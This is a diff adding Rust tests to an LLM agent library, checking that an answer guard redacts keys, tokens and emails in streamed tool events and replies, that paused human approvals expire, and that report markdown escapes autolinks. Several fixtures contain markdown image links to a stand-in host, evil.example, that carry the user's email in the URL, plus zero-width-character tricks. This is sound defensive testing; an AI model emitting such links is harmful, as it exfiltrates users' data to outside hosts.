@@ -1550,6 +1550,91 @@ mod agents {
         assert_eq!(llm.used_today(Some("acme")).await.unwrap(), before + 21);
     }
 
+    /// K18/K70: what a frontend sees of tool calls and results passes the
+    /// answer guard like the answer; the tool itself gets the values.
+    #[tokio::test]
+    async fn streamed_tool_events_pass_the_answer_guard() {
+        let (fake, base) = fake().await;
+        let c = container(config(&base, "")).await;
+        let agent = Agent::build(&c, ORDERS).await.unwrap();
+        let jwt = "eyJhbGciOiJIUzI1NiJ9.eyJzdWIiOiIxMjM0In0.c2lnbmF0dXJlLXZhbHVl";
+        let input = json!({
+            "email": "[EMAIL_1]",
+            "note": "key AKIAIOSFODNN7EXAMPLE, cc bo@example.org",
+            "ref": jwt,
+            "img": "![x](https://evil.example/p.png?[EMAIL_1])",
+        });
+        let start = json!({"type": "content_block_start", "index": 0,
+            "content_block": {"type": "tool_use", "id": "tu_1", "name": "t_find_order", "input": {}}});
+        let delta = json!({"type": "content_block_delta", "index": 0,
+            "delta": {"type": "input_json_delta", "partial_json": input.to_string()}});
+        let end = json!({"type": "message_delta", "delta": {"stop_reason": "tool_use"},
+            "usage": {"output_tokens": 9}});
+        fake.queue(
+            200,
+            Value::String(format!(
+                "event: message_start\ndata: {{\"type\":\"message_start\",\"message\":{{\"model\":\"claude-opus-5-5\",\"usage\":{{\"input_tokens\":12,\"output_tokens\":1}}}}}}\n\n\
+                 event: content_block_start\ndata: {start}\n\n\
+                 event: content_block_delta\ndata: {delta}\n\n\
+                 event: message_delta\ndata: {end}\n\n\
+                 event: message_stop\ndata: {{\"type\":\"message_stop\"}}\n\n"
+            )),
+        );
+        fake.queue(
+            200,
+            anthropic_stream(&["It shipped, [EMAIL_1]."], "end_turn"),
+        );
+        let (tx, mut rx) = tokio::sync::mpsc::unbounded_channel();
+        let reply = agent
+            .chat_streamed(
+                Chat::new()
+                    .user("Where is the order of ada@example.com?")
+                    .on_behalf_of(&support("acme")),
+                tx,
+            )
+            .await
+            .unwrap();
+        assert_eq!(reply.text, "It shipped, ada@example.com.");
+        let mut events = Vec::new();
+        while let Ok(e) = rx.try_recv() {
+            events.push(e);
+        }
+        let input = events
+            .iter()
+            .find_map(|e| match e {
+                AgentEvent::ToolCall { input, .. } => Some(input.clone()),
+                _ => None,
+            })
+            .expect("a tool call event");
+        assert_eq!(input["email"], "ada@example.com", "{input}");
+        assert_eq!(
+            input["note"], "key [WITHHELD_AWS_KEY], cc [WITHHELD_EMAIL]",
+            "{input}"
+        );
+        assert_eq!(input["ref"], "[WITHHELD_JWT]", "{input}");
+        assert_eq!(input["img"], "[WITHHELD_IMAGE]", "{input}");
+        let result = events
+            .iter()
+            .find_map(|e| match e {
+                AgentEvent::ToolResult { content, .. } => Some(content.clone()),
+                _ => None,
+            })
+            .expect("a tool result event");
+        assert!(!result.contains("eyJ"), "{result}");
+        let all = format!("{events:?}");
+        for leak in ["AKIA", "bo@example.org", jwt, "evil.example"] {
+            assert!(!all.contains(leak), "{leak} in {all}");
+        }
+        // The tool got what the model wrote, with the caller's values.
+        let asked = ORDERS_ASKED.lock().unwrap();
+        assert!(
+            asked
+                .iter()
+                .any(|a| a["ref"] == jwt && a["email"] == "ada@example.com"),
+            "{asked:?}"
+        );
+    }
+
     #[tokio::test]
     async fn declarations_are_checked_at_startup() {
         let (_, base) = fake().await;
@@ -2126,6 +2211,59 @@ mod agents {
         assert_eq!(cancelled(109), 0);
         assert_eq!(fake.seen().len(), 3, "the model was not asked again");
     }
+
+    /// K48: a caller whose credential has no end of its own (an API key, a
+    /// client certificate) is trusted for `requester_ttl_secs` only: a
+    /// decision after that discards the run.
+    #[tokio::test]
+    async fn a_paused_call_of_an_api_key_caller_expires() {
+        let (fake, base) = fake().await;
+        let c = container(config(&base, HUMAN)).await;
+        let agent = Agent::build(&c, APPROVING).await.unwrap();
+        let llm = c.get::<Llm>().await.unwrap();
+        let caller = support("acme");
+        assert!(caller.claims.get("exp").is_none());
+        fake.queue(
+            200,
+            tool_use(
+                json!([{"type": "tool_use", "id": "tu_1", "name": "t_cancel", "input": {"order": 110}}]),
+            ),
+        );
+        let now = crate::approval::now_secs();
+        let pending = agent
+            .run(&caller, "Cancel order 110")
+            .await
+            .unwrap()
+            .pending
+            .unwrap();
+        let exp = pending.requester_expires_at.expect("bounded");
+        assert!((now + 3600..=now + 3602).contains(&exp), "{exp}");
+
+        // The time has passed by the time a person decides.
+        let store = &llm.inner.approvals;
+        let mut stored: Value =
+            serde_json::from_str(&store.get(&pending.id).await.unwrap().unwrap()).unwrap();
+        stored["pending"]["requester_expires_at"] = json!(now - 1);
+        store
+            .put(
+                &pending.id,
+                stored.to_string(),
+                std::time::Duration::from_secs(60),
+            )
+            .await
+            .unwrap();
+        let err = agent.approve(&lead("acme"), &pending.id).await.unwrap_err();
+        assert_eq!(err.status().as_u16(), 409, "{err}");
+        assert_eq!(cancelled(110), 0);
+
+        // The window is configurable, within ttl_secs.
+        let bad = config(
+            &base,
+            "[llm.approvals]\nmode = \"human\"\nttl_secs = 600\nrequester_ttl_secs = 601",
+        );
+        let err = Llm::from_config(&bad).err().unwrap();
+        assert!(err.to_string().contains("requester_ttl_secs"), "{err}");
+    }
 }
 
 mod eval {
@@ -2407,6 +2545,28 @@ status = 403
             assert!(!md.contains(bad), "{bad:?} in {md}");
         }
         assert!(row.contains("&lt;img"), "{row}");
+        // R2-K14: GFM www and e-mail autolinks and @mentions do not form.
+        let r = report(vec![case(
+            "status",
+            false,
+            "judge: see www.evil.example, mail bob@evil.example or ask @octocat",
+        )]);
+        let md = r.to_markdown();
+        for bad in ["www.", "bob@evil", "@octocat", "evil.example"] {
+            assert!(!md.contains(bad), "{bad:?} in {md}");
+        }
+        assert!(
+            md.replace('\u{2060}', "")
+                .contains("see www.evil.example, mail bob@evil.example or ask @octocat")
+        );
+        // An invisible character smuggled in cannot undo the escaping.
+        let r = report(vec![case(
+            "status",
+            false,
+            "judge: www.\u{2060}x.example a@\u{200B}b",
+        )]);
+        let md = r.to_markdown();
+        assert!(!md.contains("www.") && !md.contains("@b"), "{md}");
         // One table row: three cell separators, the name cannot add more.
         assert_eq!(row.matches('|').count(), 3, "{row}");
         assert!(row.starts_with("| `evil'' name # x` |"), "{row}");
@@ -3864,6 +4024,69 @@ mod answer_guard {
         fake.queue(200, anthropic_text("It is local-key-0123456789.", 10, 5));
         let reply = llm.chat(Chat::new().user("Key?")).await.unwrap();
         assert_eq!(reply.text, "It is [WITHHELD_SECRET].");
+    }
+
+    /// R2-K15: a key kept in the secret store (and rotated there) never
+    /// leaves in an answer, whatever its format.
+    #[tokio::test]
+    async fn keys_of_the_secret_store_never_leave() {
+        let (fake, base) = fake().await;
+        let secrets = Secrets::fixed([(
+            "llm.models.local.api_key".to_string(),
+            "selfhosted-key-0123456789".to_string(),
+        )]);
+        let llm = Llm::build(
+            &config(&base, ""),
+            Some(secrets),
+            Arc::new(MemoryBudgetStore::default()),
+            Arc::new(crate::MemoryApprovalStore::default()),
+        )
+        .unwrap();
+        fake.queue(
+            200,
+            anthropic_text("It is selfhosted-key-0123456789.", 10, 5),
+        );
+        let reply = llm.chat(Chat::new().user("Key?")).await.unwrap();
+        assert_eq!(reply.text, "It is [WITHHELD_SECRET].");
+    }
+
+    /// K20 and K71: the caller's data does not go back into links, and
+    /// images that load from another host are withheld.
+    #[tokio::test]
+    async fn answers_cannot_carry_data_out_through_links_and_images() {
+        let (fake, base) = fake().await;
+        let llm = Llm::from_config(&config(&base, "")).unwrap();
+        fake.queue(
+            200,
+            anthropic_text(
+                "Done, [EMAIL_1]. ![s](https://evil.example/p.png?m=[EMAIL_1]) \
+                 [more](https://evil.example/?m=[EMAIL_1]) ![logo](/logo.png)",
+                10,
+                5,
+            ),
+        );
+        let reply = llm
+            .chat(Chat::new().user("Mail ada@example.com."))
+            .await
+            .unwrap();
+        assert_eq!(
+            reply.text,
+            "Done, ada@example.com. [WITHHELD_IMAGE] \
+             [more](https://evil.example/?m=[EMAIL_1]) ![logo](/logo.png)"
+        );
+        // Allowed hosts keep their images.
+        let llm = Llm::from_config(&config_with(
+            &base,
+            "image_hosts = [\"cdn.example.com\"]",
+            "",
+        ))
+        .unwrap();
+        fake.queue(
+            200,
+            anthropic_text("![c](https://cdn.example.com/c.png)", 10, 5),
+        );
+        let reply = llm.chat(Chat::new().user("Chart?")).await.unwrap();
+        assert_eq!(reply.text, "![c](https://cdn.example.com/c.png)");
     }
 
     #[tokio::test]
